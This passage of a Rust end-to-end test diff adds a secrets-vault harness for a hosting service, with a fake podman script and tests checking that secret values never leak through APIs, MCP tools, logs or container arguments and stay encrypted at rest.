@@ -542,6 +542,10 @@ environments:
     path_base: http://127.0.0.1:{port}
     subdomain_base: e2e.local
 auth_request_secret: {internal_secret}
+secrets:
+  backend: builtin
+  store_file: {secrets_store}
+  key_file: {secrets_key}
 smtp:
   enabled: true
   host: 127.0.0.1
@@ -567,6 +571,8 @@ git:
             webroot = dir.join("www").display(),
             apps_root = dir.join("apps").display(),
             workdir = dir.join("repo-work").display(),
+            secrets_store = dir.join("secrets.json").display(),
+            secrets_key = dir.join("secrets.key").display(),
             smtp_port = smtp.port,
             token_ttl = token_ttl,
             session_idle = session_idle,
@@ -5080,6 +5086,10 @@ environments:
     path_base: http://127.0.0.1:{port}
     subdomain_base: e2e.local
 auth_request_secret: {internal_secret}
+secrets:
+  backend: builtin
+  store_file: {secrets_store}
+  key_file: {secrets_key}
 smtp:
   enabled: true
   host: 127.0.0.1
@@ -5111,6 +5121,8 @@ storage:
         webroot = dir.join("www").display(),
         apps_root = dir.join("apps").display(),
         workdir = dir.join("repo-work").display(),
+        secrets_store = dir.join("secrets.json").display(),
+        secrets_key = dir.join("secrets.key").display(),
         smtp_port = smtp.port,
         garage_toml = dir.join("garage.toml").display(),
         garage_bin = fake.display(),
@@ -6613,6 +6625,1232 @@ async fn ac72_backup_disabled_and_admin_only() {
 }
 
 // ---------- E2E fail-loud mode + skip census (redteam round-1 MED-1) ----------
+// ---------- E5 secrets vault (#28, ADR-0024): ac73-ac88 ----------
+// Appended only: the harness internals above (start_inner/Drop/prune) are
+// owned by agent/f9-rootcause (#44) and are NOT modified here. This section
+// adds its own instance starter (secrets config section + optional fake
+// podman via the `podman_bin` config seam) and one tokio test per AC.
+
+/// Single-quote for sh -c interpolation.
+fn sh_quote(s: &str) -> String {
+    format!("'{}'", s.replace('\'', "'\\''"))
+}
+
+/// MCP tools/call helper for the E5 tests.
+async fn mcp_tool(i: &Instance, tok: &str, name: &str, args: serde_json::Value) -> Value {
+    let url = format!("{}/mcp", i.base);
+    i.client
+        .post(&url)
+        .bearer_auth(tok)
+        .json(&serde_json::json!({ "jsonrpc": "2.0", "id": 1, "method": "tools/call", "params": { "name": name, "arguments": args } }))
+        .send()
+        .await
+        .unwrap()
+        .json::<Value>()
+        .await
+        .unwrap()
+}
+
+/// Parsed tool result text of an MCP call (the pretty-printed JSON payload).
+fn mcp_text(v: &Value) -> String {
+    v["result"]["content"][0]["text"].as_str().unwrap_or("").to_string()
+}
+
+fn mcp_is_error(v: &Value) -> bool {
+    v["result"]["isError"].as_bool().unwrap_or(false)
+}
+
+/// Session login as the admin (panel flows need a cookie + CSRF, ac74/ac80).
+async fn admin_session(i: &Instance) -> (String, String) {
+    let res = i.req("POST", "/auth/login").await
+        .json(&serde_json::json!({ "login": "admin", "password": i.admin_password }))
+        .send().await.unwrap();
+    assert_eq!(res.status(), 200, "admin login for panel session: {res:?}");
+    let cookie = session_cookie(&res).expect("session cookie");
+    let csrf = csrf_for(i, &cookie);
+    (cookie, csrf)
+}
+
+/// Fake podman script (E5 e2e): records argv to podman.argv.log and the
+/// stdin of `secret create` to podman.stdin.log, keeps a tiny state dir,
+/// starts a real TCP listener on the published 127.0.0.2 port for `run`
+/// (the post-deploy healthcheck is a real /dev/tcp probe), and answers
+/// `logs` from canned-logs.txt when present (ac85). Never sees the real
+/// podman: the whole point is that argv/stdin are inspectable.
+fn write_fake_podman(dir: &std::path::Path) -> std::path::PathBuf {
+    let script = format!(
+        r#"#!/bin/sh
+DIR={dir}
+printf '%s\n' "$*" >> "$DIR/podman.argv.log"
+ST="$DIR/podman.state"
+touch "$ST.ctr" "$ST.secrets"
+case "$1" in
+  secret)
+    case "$2" in
+      create)
+        cat > "$DIR/.stdin.tmp"
+        cat "$DIR/.stdin.tmp" >> "$DIR/podman.stdin.log"
+        printf 'secret %s\n' "$3" >> "$ST.secrets"
+        exit 0 ;;
+      rm)
+        sed -i "\|^secret $3\$|d" "$ST.secrets" 2>/dev/null || true
+        exit 0 ;;
+      ls) cat "$ST.secrets" 2>/dev/null || true; exit 0 ;;
+    esac
+    exit 0 ;;
+  build|image|network|tag) exit 0 ;;
+  run)
+    ctr=""; port=""; prev=""
+    for a in "$@"; do
+      if [ "$prev" = "--name" ]; then ctr="$a"; fi
+      case "$a" in 127.0.0.2:*:*) p="${{a#127.0.0.2:}}"; port="${{p%%:*}}" ;; esac
+      prev="$a"
+    done
+    printf '%s\n' "$ctr" >> "$ST.ctr"
+    if [ -n "$port" ] && command -v python3 >/dev/null 2>&1; then
+      nohup python3 -c 'import socket,sys,time
+s=socket.socket(); s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+s.bind(("127.0.0.2", int(sys.argv[1]))); s.listen(16)
+while True:
+    try:
+        c,_=s.accept(); c.close()
+    except OSError:
+        time.sleep(0.2)
+' "$port" >/dev/null 2>&1 &
+      echo "$!" > "$ST.pid.$ctr"
+    fi
+    exit 0 ;;
+  rm|rmi)
+    last=""; for a in "$@"; do last="$a"; done
+    if [ -n "$last" ]; then
+      sed -i "\|^$last\$|d" "$ST.ctr" 2>/dev/null || true
+      if [ -f "$ST.pid.$last" ]; then kill "$(cat "$ST.pid.$last")" 2>/dev/null || true; rm -f "$ST.pid.$last"; fi
+    fi
+    exit 0 ;;
+  ps)
+    if [ "$2" = "--filter" ]; then
+      name="${{3#name=}}"; grep -x "$name" "$ST.ctr" 2>/dev/null || true
+    else
+      cat "$ST.ctr" 2>/dev/null || true
+    fi
+    exit 0 ;;
+  inspect)
+    fmt=""; prev=""
+    for a in "$@"; do if [ "$prev" = "-f" ]; then fmt="$a"; fi; prev="$a"; done
+    last=""; for a in "$@"; do last="$a"; done
+    if [ "$fmt" = '{{{{.ImageName}}}}' ]; then echo "img-$last"; else echo "{{}}"; fi
+    exit 0 ;;
+  logs)
+    cat "$DIR/canned-logs.txt" 2>/dev/null || true
+    exit 0 ;;
+esac
+exit 0
+"#,
+        dir = dir.display()
+    );
+    let p = dir.join("fake-podman");
+    std::fs::write(&p, script).unwrap();
+    use std::os::unix::fs::PermissionsExt;
+    std::fs::set_permissions(&p, std::fs::Permissions::from_mode(0o755)).unwrap();
+    p
+}
+
+/// E5 instance: same boot shape as start_inner plus a `secrets:` section
+/// (store + key inside the test dir, OUTSIDE the git workdir) and,
+/// optionally, `podman_bin` pointed at the fake podman (ac78 argv/stdin
+/// recording).
+async fn start_secrets_instance(tag: &str, git_mirror: bool, fake_podman: bool) -> Instance {
+    let manifest = std::env::var("CARGO_MANIFEST_DIR").expect("CARGO_MANIFEST_DIR");
+    let dir = std::path::Path::new(&manifest).join("target/e2e").join(uniq(&format!("oi-e2e-{tag}")));
+    let salt = env_salt(&dir.join("www").display().to_string());
+    let _ = std::fs::remove_dir_all(&dir);
+    std::fs::create_dir_all(&dir).unwrap();
+    let port = free_port();
+    let smtp = SmtpSink::start().await;
+    let internal_secret = rand_hex(32);
+    let session_secret = rand_hex(32);
+    let user = whoami();
+    let (git_enabled, git_remote, git_key) = if git_mirror {
+        let repo = dir.join("repo.git");
+        assert!(Command::new("git").args(["init", "--bare"]).arg(&repo).status().unwrap().success());
+        let key = [".ssh/id_ed25519", ".ssh/id_rsa", ".ssh/id_deployman"]
+            .iter()
+            .map(|k| std::path::Path::new(&std::env::var("HOME").unwrap()).join(k))
+            .find(|p| p.exists())
+            .expect("no default SSH key for the git test");
+        (true, format!("ssh://{user}@127.0.0.1{}", repo.display()), key.display().to_string())
+    } else {
+        (false, String::new(), String::new())
+    };
+    let podman_bin = if fake_podman { write_fake_podman(&dir).display().to_string() } else { String::new() };
+    let cfg = format!(
+        r#"server:
+  listen: 127.0.0.1:{port}
+  public_url: http://127.0.0.1:{port}
+kubernetes:
+  namespace: mssf
+  site_image: nginx:alpine
+  node_ip: 127.0.0.1
+  max_html_bytes: 900000
+auth:
+  session_secret: {session_secret}
+  default_max_sites: 50
+  token_ttl_secs: 3600
+  session_idle_ttl_secs: 3600
+  users: []
+default_environment: vps-test
+environments:
+  vps-test:
+    type: vps
+    host: 127.0.0.1
+    user: {user}
+    webroot: {webroot}
+    apps_root: {apps_root}
+    path_base: http://127.0.0.1:{port}
+    subdomain_base: e2e.local
+    podman_bin: {podman_bin}
+auth_request_secret: {internal_secret}
+secrets:
+  backend: builtin
+  store_file: {store_file}
+  key_file: {key_file}
+smtp:
+  enabled: true
+  host: 127.0.0.1
+  port: {smtp_port}
+  encryption: none
+  username: ""
+  password: ""
+  from: "on-internet test <no-reply@on-internet.cloud>"
+ops:
+  enabled: false
+  notify_email: ops-admin@example.test
+  interval_secs: 0
+  cert_path: ""
+  storage_threshold_mb: 0
+  cooldown_secs: 900
+git:
+  enabled: {git_enabled}
+  remote: "{git_remote}"
+  branch: main
+  workdir: {workdir}
+  identity_file: "{git_key}"
+"#,
+        webroot = dir.join("www").display(),
+        apps_root = dir.join("apps").display(),
+        workdir = dir.join("repo-work").display(),
+        store_file = dir.join("secrets.json").display(),
+        key_file = dir.join("secrets.key").display(),
+        smtp_port = smtp.port,
+        podman_bin = if podman_bin.is_empty() { "podman".to_string() } else { podman_bin },
+    );
+    let cfg_path = dir.join("config.yaml");
+    std::fs::write(&cfg_path, cfg).unwrap();
+    let stdout_file = std::fs::File::create(dir.join("stdout.log")).unwrap();
+    let stderr_file = std::fs::File::create(dir.join("stderr.log")).unwrap();
+    let mut child = Command::new(env!("CARGO_BIN_EXE_on-internet"))
+        .env("ON_INTERNET_CONFIG", &cfg_path)
+        .env("RUST_LOG", "on_internet=debug,info")
+        .stdout(stdout_file)
+        .stderr(stderr_file)
+        .spawn()
+        .expect("spawn on-internet (secrets instance)");
+    let base = format!("http://127.0.0.1:{port}");
+    let client = reqwest::Client::builder().timeout(Duration::from_secs(30)).build().unwrap();
+    let mut up = false;
+    for _ in 0..150 {
+        if let Ok(r) = client.get(format!("{base}/healthz")).send().await {
+            if r.status().is_success() { up = true; break; }
+        }
+        if let Ok(Some(_)) = child.try_wait() {
+            panic!("binary died before listening (see {:?})", dir.join("stderr.log"));
+        }
+        tokio::time::sleep(Duration::from_millis(100)).await;
+    }
+    assert!(up, "healthz never reached (secrets instance)");
+    let admin_token = std::fs::read_to_string(dir.join("config.yaml.bootstrap-token")).unwrap().trim().to_string();
+    let bootstrap_password = std::fs::read_to_string(dir.join("config.yaml.bootstrap-password")).unwrap().trim().to_string();
+    let mut i = Instance {
+        base,
+        dir: dir.clone(),
+        child,
+        client,
+        smtp,
+        admin_token,
+        admin_password: bootstrap_password.clone(),
+        internal_secret,
+        salt,
+    };
+    // same #21 bootstrap dance as start_inner: forced password change, then
+    // roll the principal token.
+    let res = i.req("POST", "/auth/login").await
+        .json(&serde_json::json!({ "login": "admin", "password": bootstrap_password }))
+        .send().await.unwrap();
+    assert_eq!(res.status(), 200, "bootstrap admin login (secrets harness)");
+    let cookie = session_cookie(&res).expect("bootstrap session cookie");
+    let csrf = csrf_for(&i, &cookie);
+    let new_password = format!("E2e-{}", rand_hex(24));
+    let res = i.req("POST", "/auth/set-password").await
+        .header(reqwest::header::COOKIE, &cookie)
+        .header("x-oi-csrf", &csrf)
+        .json(&serde_json::json!({ "current_password": bootstrap_password, "new_password": new_password }))
+        .send().await.unwrap();
+    assert_eq!(res.status(), 204, "forced password change (secrets harness)");
+    i.admin_password = new_password.clone();
+    let mut res = i.req("POST", "/users/admin/tokens/principal/rotate").await
+        .bearer_auth(&i.admin_token)
+        .send().await.unwrap();
+    if res.status() != 200 {
+        let res2 = i.req("POST", "/auth/login").await
+            .json(&serde_json::json!({ "login": "admin", "password": new_password }))
+            .send().await.unwrap();
+        assert_eq!(res2.status(), 200, "re-login for token rollout (secrets harness)");
+        let cookie2 = session_cookie(&res2).expect("session for rollout");
+        let csrf2 = csrf_for(&i, &cookie2);
+        res = i.req("POST", "/users/admin/tokens/principal/rotate").await
+            .header(reqwest::header::COOKIE, &cookie2)
+            .header("x-oi-csrf", &csrf2)
+            .send().await.unwrap();
+    }
+    assert_eq!(res.status(), 200, "token rollout (secrets harness)");
+    let rotated: Value = res.json().await.unwrap();
+    i.admin_token = rotated["token"].as_str().unwrap().to_string();
+    assert!(!i.admin_token.is_empty());
+    i
+}
+
+/// Boot-refusal probe (ac77): spawn the binary on a config and expect it to
+/// EXIT non-zero before listening, returning stderr. No ssh involved (the
+/// secrets boot check runs before any provider call).
+fn boot_refusal_stderr(cfg_yaml: &str) -> String {
+    let manifest = std::env::var("CARGO_MANIFEST_DIR").expect("CARGO_MANIFEST_DIR");
+    let dir = std::path::Path::new(&manifest).join("target/e2e").join(uniq("oi-e2e-bootfail"));
+    let _ = std::fs::remove_dir_all(&dir);
+    std::fs::create_dir_all(&dir).unwrap();
+    let cfg_path = dir.join("config.yaml");
+    std::fs::write(&cfg_path, cfg_yaml).unwrap();
+    let out = Command::new(env!("CARGO_BIN_EXE_on-internet"))
+        .env("ON_INTERNET_CONFIG", &cfg_path)
+        .env("RUST_LOG", "on_internet=debug,info")
+        .output()
+        .expect("spawn boot-refusal probe");
+    let _ = std::fs::remove_dir_all(&dir);
+    assert!(!out.status.success(), "ac77: the boot MUST refuse this config");
+    String::from_utf8_lossy(&out.stderr).to_string()
+}
+
+/// Minimal config skeleton for the boot-refusal probes, with a secrets
+/// section override.
+fn bootfail_cfg(secrets_section: &str) -> String {
+    let manifest = std::env::var("CARGO_MANIFEST_DIR").expect("CARGO_MANIFEST_DIR");
+    let dir = std::path::Path::new(&manifest).join("target/e2e").join(uniq("oi-e2e-bootfail-cfg"));
+    let _ = std::fs::remove_dir_all(&dir);
+    std::fs::create_dir_all(&dir).unwrap();
+    let cfg = format!(
+        r#"server:
+  listen: 127.0.0.1:1
+kubernetes:
+  namespace: mssf
+  site_image: nginx:alpine
+  node_ip: 127.0.0.1
+  max_html_bytes: 900000
+auth:
+  session_secret: abcdef0123456789abcdef0123456789abcdef0123456789abcdef0123456789
+  users: []
+default_environment: vps-test
+environments:
+  vps-test:
+    type: vps
+    host: 127.0.0.1
+    user: root
+    webroot: {webroot}
+    apps_root: {apps_root}
+{secrets}
+git:
+  enabled: false
+  remote: ""
+  branch: main
+  workdir: {workdir}
+"#,
+        webroot = dir.join("www").display(),
+        apps_root = dir.join("apps").display(),
+        workdir = dir.join("repo-work").display(),
+        secrets = secrets_section.replace("{DIR}", &dir.display().to_string()),
+    );
+    let _ = std::fs::remove_dir_all(&dir);
+    cfg
+}
+
+/// Create a kind=app site over MCP with a minimal (never really built when
+/// the fake podman is installed) project folder.
+async fn mcp_create_app(i: &Instance, tok: &str, name: &str) -> Value {
+    let mut files = serde_json::Map::new();
+    files.insert("Dockerfile".to_string(), serde_json::json!("FROM scratch\nCOPY . .\n"));
+    files.insert("main.py".to_string(), serde_json::json!("print('e5 test app')\n"));
+    let v = mcp_tool(i, tok, "create_site", serde_json::json!({
+        "name": name, "kind": "app",
+        "files": serde_json::Value::Object(files),
+        "public": false,
+    })).await;
+    assert!(!mcp_is_error(&v), "create_site app {name}: {}", mcp_text(&v));
+    v
+}
+
+/// ac73 — generated secret via MCP: metadata only, no value/length/hash
+/// field; version 1, kind generated, state set, agent_linkable true.
+#[tokio::test]
+async fn ac73_create_secret_generated_mcp_metadata_only() {
+    let i = start_secrets_instance("e5-ac73", false, false).await;
+    let v = mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({
+        "name": "API_KEY", "generate": { "bytes": 32, "encoding": "hex" }
+    })).await;
+    assert!(!mcp_is_error(&v), "create_secret: {}", mcp_text(&v));
+    let m: Value = serde_json::from_str(&mcp_text(&v)).unwrap();
+    assert_eq!(m["name"], "API_KEY");
+    assert_eq!(m["kind"], "generated");
+    assert_eq!(m["state"], "set");
+    assert_eq!(m["version"], 1);
+    assert_eq!(m["agent_linkable"], true);
+    assert_eq!(m["grants"].as_array().unwrap().len(), 0);
+    for forbidden in ["value", "ciphertext", "nonce", "hash", "length", "secret"] {
+        assert!(m.get(forbidden).is_none(), "ac73: no {forbidden} field in the metadata: {m}");
+    }
+    // the raw tool text must not carry a 64-hex value either
+    let txt = mcp_text(&v);
+    assert!(!regex_like_hex64(&txt), "no 64-hex value in the response: {txt}");
+    // audit event with source=mcp
+    let res = i.admin("GET", "/admin/audit?type=secret_create").await.send().await.unwrap();
+    let page: Value = res.json().await.unwrap();
+    assert!(page["events"].as_array().unwrap().iter().any(|e| e["action"] == "secret_create" && e["target"] == "admin/API_KEY" && e["source"] == "mcp"),
+        "secret_create audit event: {page}");
+    let log = std::fs::read_to_string(i.dir.join("stdout.log")).unwrap();
+    assert!(log.contains("[audit] secret_create actor=admin target=admin/API_KEY"), "audit line in the service log");
+    // REST list shows the same metadata-only shape
+    let res = i.admin("GET", "/secrets").await.send().await.unwrap();
+    let list: Value = res.json().await.unwrap();
+    let s = &list["secrets"][0];
+    assert_eq!(s["name"], "API_KEY");
+    assert!(s.get("value").is_none() && s.get("ciphertext").is_none());
+}
+
+/// 64+ consecutive hex chars (what a 32-byte hex value would look like).
+fn regex_like_hex64(s: &str) -> bool {
+    let mut run = 0usize;
+    for b in s.bytes() {
+        if b.is_ascii_hexdigit() {
+            run += 1;
+            if run >= 64 {
+                return true;
+            }
+        } else {
+            run = 0;
+        }
+    }
+    false
+}
+
+/// ac74 — filled slot: unset + panel deep link; bearer value write refused
+/// 403 and stores nothing; panel (session + CSRF) fill seals it.
+#[tokio::test]
+async fn ac74_filled_slot_human_only_value_entry() {
+    let i = start_secrets_instance("e5-ac74", false, false).await;
+    let v = mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({ "name": "SESSION_KEY" })).await;
+    let m: Value = serde_json::from_str(&mcp_text(&v)).unwrap();
+    assert_eq!(m["kind"], "filled");
+    assert_eq!(m["state"], "unset");
+    assert_eq!(m["agent_linkable"], false);
+    assert_eq!(m["panel_link"], "/panel/secrets?fill=SESSION_KEY", "panel deep link: {m}");
+    // bearer value write -> 403, nothing stored
+    let canary = format!("canary-{}", rand_hex(16));
+    let res = i.admin("POST", "/secrets/SESSION_KEY/fill").await
+        .json(&serde_json::json!({ "value": canary }))
+        .send().await.unwrap();
+    assert_eq!(res.status(), 403, "bearer fill must be refused (ac74): {res:?}");
+    let res = i.admin("GET", "/secrets").await.send().await.unwrap();
+    let list: Value = res.json().await.unwrap();
+    assert_eq!(list["secrets"][0]["state"], "unset", "bearer fill stored nothing");
+    // panel fill (session cookie + CSRF) -> sealed
+    let (cookie, csrf) = admin_session(&i).await;
+    let res = i.req("POST", "/secrets/SESSION_KEY/fill").await
+        .header(reqwest::header::COOKIE, &cookie)
+        .header("x-oi-csrf", &csrf)
+        .json(&serde_json::json!({ "value": canary }))
+        .send().await.unwrap();
+    assert_eq!(res.status(), 200, "panel fill accepted: {res:?}");
+    let body: Value = res.json().await.unwrap();
+    assert_eq!(body["state"], "set");
+    assert_eq!(body["version"], 2);
+    // the canary is sealed at rest: absent from the store file
+    let store = std::fs::read_to_string(i.dir.join("secrets.json")).unwrap();
+    assert!(!store.contains(&canary), "canary in clear in the store file");
+    // audit: secret_fill with source=panel
+    let res = i.admin("GET", "/admin/audit?type=secret_fill").await.send().await.unwrap();
+    let page: Value = res.json().await.unwrap();
+    assert!(page["events"].as_array().unwrap().iter().any(|e| e["source"] == "panel" && e["target"] == "admin/SESSION_KEY"),
+        "secret_fill source=panel: {page}");
+}
+
+/// ac75 — write-only canary sweep over every listed surface + the MCP tool
+/// schemas must not declare a value-accepting property.
+#[tokio::test]
+async fn ac75_canary_sweep_all_surfaces_and_schemas() {
+    let i = start_secrets_instance("e5-ac75", false, false).await;
+    let canary = format!("CANARY-{}", rand_hex(24));
+    mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({ "name": "DB_PASSWORD" })).await;
+    let (cookie, csrf) = admin_session(&i).await;
+    let res = i.req("POST", "/secrets/DB_PASSWORD/fill").await
+        .header(reqwest::header::COOKIE, &cookie)
+        .header("x-oi-csrf", &csrf)
+        .json(&serde_json::json!({ "value": canary.clone() }))
+        .send().await.unwrap();
+    assert_eq!(res.status(), 200);
+    let b64 = {
+        // base64 of the canary (standard alphabet)
+        const TBL: &[u8; 64] = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+        let data = canary.as_bytes();
+        let mut out = String::new();
+        for chunk in data.chunks(3) {
+            let b = [chunk[0], *chunk.get(1).unwrap_or(&0), *chunk.get(2).unwrap_or(&0)];
+            let n = ((b[0] as u32) << 16) | ((b[1] as u32) << 8) | b[2] as u32;
+            out.push(TBL[(n >> 18) as usize & 63] as char);
+            out.push(TBL[(n >> 12) as usize & 63] as char);
+            out.push(if chunk.len() > 1 { TBL[(n >> 6) as usize & 63] as char } else { '=' });
+            out.push(if chunk.len() > 2 { TBL[n as usize & 63] as char } else { '=' });
+        }
+        out
+    };
+    // REST surfaces
+    for path in ["/secrets", "/sites", "/auth/whoami", "/api/me/overview", "/admin/audit", "/panel/secrets"] {
+        let res = i.admin("GET", path).await.send().await.unwrap();
+        let body = res.text().await.unwrap();
+        assert!(!body.contains(&canary) && !body.contains(&b64), "ac75: canary leaked via {path}");
+    }
+    // a site status surface too (error responses included — nothing may leak)
+    for path in ["/sites/ghost"] {
+        let res = i.admin("GET", path).await.send().await.unwrap();
+        let body = res.text().await.unwrap();
+        assert!(!body.contains(&canary), "ac75: canary leaked via {path}");
+    }
+    // MCP surfaces
+    for tool in ["list_secrets", "list_sites", "account_info", "me_overview", "list_audit"] {
+        let args = if tool == "list_sites" || tool == "list_secrets" { serde_json::json!({}) } else { serde_json::json!({}) };
+        let v = mcp_tool(&i, &i.admin_token, tool, args).await;
+        let txt = mcp_text(&v);
+        assert!(!txt.contains(&canary) && !txt.contains(&b64), "ac75: canary leaked via MCP {tool}");
+    }
+    let v = mcp_tool(&i, &i.admin_token, "get_site_status", serde_json::json!({ "name": "ghost" })).await;
+    assert!(!mcp_text(&v).contains(&canary), "ac75: canary leaked via get_site_status");
+    // MCP tool schemas: no property accepting a value on the secret tools
+    let url = format!("{}/mcp", i.base);
+    let v: Value = i.client.post(&url).bearer_auth(&i.admin_token)
+        .json(&serde_json::json!({ "jsonrpc": "2.0", "id": 1, "method": "tools/list", "params": {} }))
+        .send().await.unwrap().json().await.unwrap();
+    let tools = v["result"]["tools"].as_array().unwrap();
+    for t in tools {
+        let name = t["name"].as_str().unwrap_or("");
+        if ["create_secret", "list_secrets", "link_secret", "unlink_secret", "rotate_secret", "delete_secret"].contains(&name) {
+            let schema = serde_json::to_string(&t["inputSchema"]).unwrap();
+            for prop in ["\"value\"", "\"secret\"", "\"password\"", "\"plaintext\""] {
+                assert!(!schema.contains(prop), "ac75: tool {name} schema declares {prop}");
+            }
+        }
+    }
+    // the service log must not carry the canary either
+    let log = std::fs::read_to_string(i.dir.join("stdout.log")).unwrap();
+    assert!(!log.contains(&canary), "ac75: canary in the service log");
+}
+
+/// ac76 (e2e part) — encrypted at rest: store 0600, key 0400, canary absent
+/// from the store file, config.yaml and the service log. (The AAD
+/// ciphertext-portability check is a unit test in src/secrets.rs.)
+#[tokio::test]
+async fn ac76_encrypted_at_rest_file_modes() {
+    use std::os::unix::fs::PermissionsExt;
+    let i = start_secrets_instance("e5-ac76", false, false).await;
+    let canary = format!("CANARY-{}", rand_hex(24));
+    mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({ "name": "AT_REST" })).await;
+    let (cookie, csrf) = admin_session(&i).await;
+    let res = i.req("POST", "/secrets/AT_REST/fill").await
+        .header(reqwest::header::COOKIE, &cookie)
+        .header("x-oi-csrf", &csrf)
+        .json(&serde_json::json!({ "value": canary.clone() }))
+        .send().await.unwrap();
+    assert_eq!(res.status(), 200);
+    let sp = std::fs::metadata(i.dir.join("secrets.json")).unwrap();
+    let kp = std::fs::metadata(i.dir.join("secrets.key")).unwrap();
+    assert_eq!(sp.permissions().mode() & 0o777, 0o600, "store file 0600");
+    assert_eq!(kp.permissions().mode() & 0o777, 0o400, "key file 0400");
+    assert_eq!(kp.len(), 32, "32-byte key");
+    let store = std::fs::read_to_string(i.dir.join("secrets.json")).unwrap();
+    assert!(!store.contains(&canary), "canary in clear in the store");
+    assert!(store.contains("\"ciphertext\""), "ciphertext field present: {store}");
+    let cfg = std::fs::read_to_string(i.dir.join("config.yaml")).unwrap();
+    assert!(!cfg.contains(&canary), "canary in config.yaml");
+    let log = std::fs::read_to_string(i.dir.join("stdout.log")).unwrap();
+    assert!(!log.contains(&canary), "canary in the service log");
+}
+
+/// ac77 — fail-closed boot: non-builtin backend, missing/wrong key, and
+/// store/key path inside the git workdir all refuse the boot with an
+/// explicit error.
+#[tokio::test]
+async fn ac77_fail_closed_boot_and_path_confinement() {
+    // non-builtin backend
+    let err = boot_refusal_stderr(&bootfail_cfg("secrets:\n  backend: vault\n  store_file: {DIR}/secrets.json\n  key_file: {DIR}/secrets.key\n"));
+    assert!(err.contains("builtin"), "backend refusal names the cause: {err}");
+    // confinement: store inside the git workdir
+    let err = boot_refusal_stderr(&bootfail_cfg("secrets:\n  backend: builtin\n  store_file: {DIR}/repo-work/secrets.json\n  key_file: {DIR}/secrets.key\n"));
+    assert!(err.contains("git.workdir"), "confinement refusal names git.workdir: {err}");
+    // wrong key: boot once to create store+key, then corrupt the key file
+    let cfg = bootfail_cfg("secrets:\n  backend: builtin\n  store_file: {DIR}/secrets.json\n  key_file: {DIR}/secrets.key\n");
+    // create a record via a healthy boot: use the running instance path instead —
+    // simpler: boot a healthy instance is covered by every other test; here we
+    // simulate a store present with a mismatched key by writing both files.
+    let manifest = std::env::var("CARGO_MANIFEST_DIR").unwrap();
+    let dir = std::path::Path::new(&manifest).join("target/e2e").join(uniq("oi-e2e-ac77c"));
+    let _ = std::fs::remove_dir_all(&dir);
+    std::fs::create_dir_all(&dir).unwrap();
+    // hand-craft a store with a canary sealed under key A, then boot with key B
+    let store = r#"{"version":1,"canary":{"nonce":"AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA=","ciphertext":"AAAA"},"records":[]}"#;
+    std::fs::write(dir.join("secrets.json"), store).unwrap();
+    std::fs::write(dir.join("secrets.key"), [7u8; 32]).unwrap();
+    let cfg2 = format!(
+        r#"server:
+  listen: 127.0.0.1:1
+kubernetes:
+  namespace: mssf
+  site_image: nginx:alpine
+  node_ip: 127.0.0.1
+  max_html_bytes: 900000
+auth:
+  session_secret: abcdef0123456789abcdef0123456789abcdef0123456789abcdef0123456789
+  users: []
+default_environment: vps-test
+environments:
+  vps-test:
+    type: vps
+    host: 127.0.0.1
+    user: root
+    webroot: {webroot}
+    apps_root: {apps}
+secrets:
+  backend: builtin
+  store_file: {store}
+  key_file: {key}
+git:
+  enabled: false
+  remote: ""
+  branch: main
+  workdir: {workdir}
+"#,
+        webroot = dir.join("www").display(),
+        apps = dir.join("apps").display(),
+        store = dir.join("secrets.json").display(),
+        key = dir.join("secrets.key").display(),
+        workdir = dir.join("repo-work").display(),
+    );
+    let err = boot_refusal_stderr(&cfg2);
+    assert!(err.contains("canary"), "wrong-key refusal names the canary check: {err}");
+    let _ = std::fs::remove_dir_all(&dir);
+}
+
+/// ac78 — file injection, stdin only: with a granted filled secret holding
+/// <CANARY>, the fake podman argv log carries no canary and no --env with
+/// it, the mount flag targets /run/secrets/NAME mode=0400, the build line
+/// has no --secret, and the stdin log carries the canary exactly on
+/// `secret create`.
+#[tokio::test]
+async fn ac78_podman_secret_stdin_only_file_injection() {
+    if !e2e_ssh_gate_strict("ac78_podman_secret_stdin_only_file_injection") { return; }
+    let i = start_secrets_instance("e5-ac78", false, true).await;
+    mcp_create_app(&i, &i.admin_token, "vaultapp").await;
+    let canary = format!("CANARY-{}", rand_hex(24));
+    // filled secret pre-linked to the app at creation (the ONE allowed grant)
+    let v = mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({
+        "name": "APP_TOKEN", "link_site": "vaultapp"
+    })).await;
+    let m: Value = serde_json::from_str(&mcp_text(&v)).unwrap();
+    assert_eq!(m["grants"][0], "vaultapp", "pre-link at creation: {m}");
+    let (cookie, csrf) = admin_session(&i).await;
+    let res = i.req("POST", "/secrets/APP_TOKEN/fill").await
+        .header(reqwest::header::COOKIE, &cookie)
+        .header("x-oi-csrf", &csrf)
+        .json(&serde_json::json!({ "value": canary.clone() }))
+        .send().await.unwrap();
+    assert_eq!(res.status(), 200, "fill triggers the rollout: {res:?}");
+    // redeploy the app so build_run_app materializes the grant
+    let v = mcp_tool(&i, &i.admin_token, "redeploy_site", serde_json::json!({ "name": "vaultapp" })).await;
+    assert!(!mcp_is_error(&v), "redeploy: {}", mcp_text(&v));
+    let argv = std::fs::read_to_string(i.dir.join("podman.argv.log")).unwrap_or_default();
+    let stdinlog = std::fs::read_to_string(i.dir.join("podman.stdin.log")).unwrap_or_default();
+    assert!(!argv.contains(&canary), "ac78: canary in a podman argv:\n{argv}");
+    assert!(stdinlog.contains(&canary), "ac78: canary on stdin of secret create");
+    assert!(argv.contains("secret create") && argv.contains("oi-sec-"), "podman secret created: {argv}");
+    let run_lines: Vec<&str> = argv.lines().filter(|l| l.contains(" run ")).collect();
+    assert!(run_lines.iter().any(|l| l.contains("--secret") && l.contains("target=/run/secrets/APP_TOKEN") && l.contains("mode=0400")),
+        "mount flag on run: {argv}");
+    let build_lines: Vec<&str> = argv.lines().filter(|l| l.contains(" build ")).collect();
+    assert!(build_lines.iter().all(|l| !l.contains("--secret")), "ac78: build never receives a secret");
+    assert!(argv.contains("OI_SECRETS_DIR=/run/secrets"), "non-secret pointer env present");
+    // the service log and the store never see the canary
+    let log = std::fs::read_to_string(i.dir.join("stdout.log")).unwrap();
+    assert!(!log.contains(&canary), "ac78: canary in the service log");
